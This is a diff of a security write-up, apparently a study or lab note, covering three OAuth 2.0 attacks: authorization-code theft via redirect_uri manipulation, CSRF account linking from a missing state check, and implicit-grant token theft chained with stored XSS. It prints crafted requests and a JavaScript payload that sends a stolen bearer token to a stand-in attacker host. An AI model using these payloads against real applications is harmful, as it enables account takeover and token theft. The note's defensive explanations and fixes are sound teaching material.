@@ -17,40 +17,31 @@ draft: false
   inventing specifics that weren't actually captured.
 -->
 
-## Overview
+**Framework:** OAuth 2.0 (RFC 6749) · **Flows in scope:** Authorization Code, Implicit, Resource Owner Password Credentials, Client Credentials · **Tools:** Burp Suite, browser DevTools
 
-| | |
-|---|---|
-| **Framework** | OAuth 2.0 (RFC 6749) |
-| **Flows covered** | Authorization Code, Implicit, Resource Owner Password Credentials, Client Credentials |
-| **Vulnerabilities** | Authorization-code theft via `redirect_uri` manipulation; CSRF via missing `state`; implicit-grant token theft via stored XSS |
-| **Root causes** | Loose redirect validation, missing session-bound `state`, browser-exposed tokens combined with an unrelated output-encoding bug |
+OAuth 2.0 is an authorization framework, not an authentication protocol — a distinction that matters here, because none of the three bugs below are cryptographic weaknesses. Each one is a flow-validation step the implementation quietly skipped. Four parties take part: the **resource owner** (the user), the **client** (the app requesting access), the **authorization server** (which authenticates the user and issues tokens), and the **resource server** (which accepts those tokens). Two parameters carry almost all of the security-relevant work in the flow — `redirect_uri`, which tells the authorization server where to send the response, and `state`, which binds that response back to the session that originally requested it — so we went after both of them, then looked at what happens when the access token itself is handed to the browser in the clear.
 
-## Background
+## 1. Hijacking the authorization code via redirect_uri manipulation
 
-OAuth 2.0 is an authorization framework, not an authentication protocol — a distinction that matters, because most real-world OAuth bugs aren't cryptographic weaknesses, they're flow-validation steps that an implementation quietly skipped. Four parties take part: the **resource owner** (the user), the **client** (the app requesting access), the **authorization server** (which authenticates the user and issues tokens), and the **resource server** (which accepts those tokens). Two parameters do almost all the security-relevant work in the flow: `redirect_uri`, which tells the authorization server where to send the response, and `state`, which binds that response back to the session that originally requested it.
-
-## Scenario 1: redirect_uri manipulation → authorization-code capture
-
-When an authorization server validates `redirect_uri` loosely — accepting an untrusted subdomain, a substring match, or any unregistered destination at all — an attacker crafts an authorization request with `redirect_uri` pointed at a host they control:
+We started by looking at how the authorization server validated `redirect_uri`. A loose validator — one that accepts an untrusted subdomain, a substring match, or any destination that was never actually pre-registered — lets us simply ask the server to send the response somewhere we control:
 
 ```http
 GET /oauthdemo/oauth_login/?redirect_uri=http://attacker-controlled.example/callback HTTP/1.1
 Host: auth.example.com
 ```
 
-When the victim authenticates and approves, the authorization server's 302 redirect carries the one-time authorization code to the attacker's page instead of the legitimate client:
+Once the victim authenticates and approves the request, the authorization server's redirect carries the one-time authorization code straight to our page instead of the legitimate client:
 
 ```http
 HTTP/1.1 302 Found
 Location: http://attacker-controlled.example/callback?code=AUTHORIZATION_CODE
 ```
 
-A few lines of JavaScript on that page read the code off `window.location.search` and exfiltrate it. Capturing the code isn't automatically a full compromise — a code that's short-lived, single-use, bound to the registered `redirect_uri`, and protected by PKCE still requires the attacker to hold the original `code_verifier` to redeem it. That's exactly why exact-match redirect validation and PKCE are treated as complementary defences rather than alternatives to each other.
+A few lines of JavaScript on that page read the code off `window.location.search` and exfiltrate it to us. This didn't hand us a full account takeover by itself — a code that's short-lived, single-use, bound to the registered `redirect_uri`, and protected by PKCE still requires the `code_verifier` to redeem, which we never had. That's exactly why exact-match redirect validation and PKCE are treated as complementary controls rather than substitutes for each other: beating one without the other still leaves you empty-handed.
 
-## Scenario 2: missing state → CSRF-driven account linking
+## 2. Forcing an account link with a missing state parameter
 
-This scenario is easy to misread, because the attacker isn't stealing the victim's code — they're using their *own*. The attacker logs into the client application as themselves, triggers an OAuth flow (e.g. a "sync my contacts" feature), and obtains a valid authorization code tied to their own external account. They then get the victim's browser — already authenticated to the client app — to visit a crafted callback URL carrying that code:
+This one is easy to misread at first, because we weren't stealing the victim's code — we used our own. We logged into the client application as ourselves, triggered an OAuth flow (a "sync my contacts" feature), and walked away with a valid authorization code tied to our own external account. The next step was getting the victim's browser — already authenticated to the client app — to visit a crafted callback URL carrying that code:
 
 ```http
 GET /callbackcsrf.php?code=ATTACKERS_OWN_AUTH_CODE HTTP/1.1
@@ -58,17 +49,17 @@ Host: client.example.com
 Cookie: session=VICTIM_SESSION
 ```
 
-If the client never generated or never validates a `state` value, it has no way to tell this authorization response wasn't the one it originally issued for this session — so it processes the attacker's code using the victim's authenticated session, potentially linking the attacker's external OAuth identity to the victim's account. The impact from there depends entirely on what the application lets a linked account do.
+Because the client never generated or validated a `state` value, it had no way to tell this authorization response wasn't the one it originally issued for this session. It processed our code using the victim's authenticated session, linking our external OAuth identity to their account. From there, the impact is entirely a function of what the application lets a linked account do — this is a CSRF bug wearing an OAuth costume, and it should be tested exactly like one.
 
-## Scenario 3: implicit grant + stored XSS → bearer token theft
+## 3. Chaining the implicit grant with stored XSS to steal a bearer token
 
-`response_type=token` (the Implicit Grant) returns the access token directly in the URL fragment rather than as an exchangeable code:
+For the third scenario, we turned to `response_type=token` — the Implicit Grant — which returns the access token directly in the URL fragment instead of as an exchangeable code:
 
 ```text
 http://client.example.com/callback.php#access_token=ABC123&token_type=Bearer
 ```
 
-The fragment never reaches the server — but any JavaScript running on that page can read it via `window.location.hash`. If the same application has an unrelated stored-XSS flaw (user-submitted content echoed back without output encoding), an attacker's stored payload runs in the victim's browser on the callback page, parses the fragment, and exfiltrates the token with a simple image-beacon request that needs no CORS exception:
+The fragment never reaches the server, but any JavaScript already running on that page can read it via `window.location.hash`. The same application had an unrelated stored-XSS flaw — user-submitted content echoed back without output encoding — which gave us exactly that. Our stored payload ran in the victim's browser on the callback page, parsed the fragment, and exfiltrated the token with a simple image-beacon request that needs no CORS exception:
 
 ```javascript
 var hash = window.location.hash.substr(1);
@@ -80,23 +71,18 @@ var params = hash.split('&').reduce(function (res, item) {
 new Image().src = 'https://attacker.example/steal?token=' + params.access_token;
 ```
 
-Neither bug alone is catastrophic on its own terms; combined, the fragment-exposed token and the stored-XSS sink complete a full token-theft chain.
+Neither bug was catastrophic on its own — a fragment-exposed token with no way to read it, or an XSS sink on a page with nothing worth stealing. Chained together, they completed a full token-theft path from page load to exfiltrated bearer token.
 
-## Root cause and the fix for each
+## Conclusion
 
-| Scenario | Root cause | Fix |
-|---|---|---|
-| redirect_uri manipulation | Substring/wildcard match instead of exact registered-URI match | Exact-match `redirect_uri` validation; reject anything not pre-registered |
-| Missing-state CSRF | No `state` generated, stored, or validated per session | Generate a random `state`, bind it to the session, validate on return, reject mismatches |
-| Implicit grant + XSS | Token exposed in URL fragment, plus an unescaped output sink elsewhere | Retire the implicit grant for Authorization Code + PKCE; fix the output-encoding bug independently |
+1. Looser-than-exact `redirect_uri` validation let us redirect a legitimate authorization code to a page we controlled.
+2. A missing `state` parameter let us force our own authorization code into the victim's session, with no way for the client to detect the mismatch.
+3. The implicit grant's fragment-exposed token, combined with an unrelated stored-XSS bug, gave us a full client-side path to a stolen bearer token.
 
-## Takeaways
+None of these three bugs lives in OAuth's cryptography — each is a validation step the spec makes *possible* to skip, not one a secure implementation can afford to. The fixes are correspondingly unglamorous: exact-match `redirect_uri` validation against a pre-registered allowlist, a random `state` value generated, session-bound, and checked on every return, and retiring the implicit grant in favor of Authorization Code + PKCE so no token ever has to pass through a URL fragment in the first place — paired with fixing the output-encoding bug that made the XSS possible at all.
 
-- None of these three bugs lives in OAuth's cryptography — each is a validation step the spec makes *possible* to skip, not one a secure implementation can actually afford to.
-- `redirect_uri` is the single most attacked OAuth parameter; exact-match validation is non-negotiable.
-- A missing `state` parameter is a CSRF bug wearing an OAuth costume — test for it the same way you'd test any other CSRF-protected flow.
-- The implicit grant's biggest danger isn't the flow itself, it's what else on that origin can read `window.location.hash` — which is why it's deprecated in favor of Authorization Code + PKCE for every client type today.
+## References
 
-## See also
-
-The private study workspace's OAuth 2.0 page covers the full protocol (flows, PKCE, OpenID Connect boundaries) along with these three scenarios in more depth.
+- [RFC 6749 — The OAuth 2.0 Authorization Framework](https://www.rfc-editor.org/rfc/rfc6749)
+- [OWASP Cheat Sheet Series — OAuth 2.0 and OpenID Connect](https://cheatsheetseries.owasp.org/cheatsheets/OAuth2_Cheat_Sheet.html)
+- The private study workspace's OAuth 2.0 page, which covers the full protocol (flows, PKCE, OpenID Connect boundaries) alongside these three scenarios in more depth.
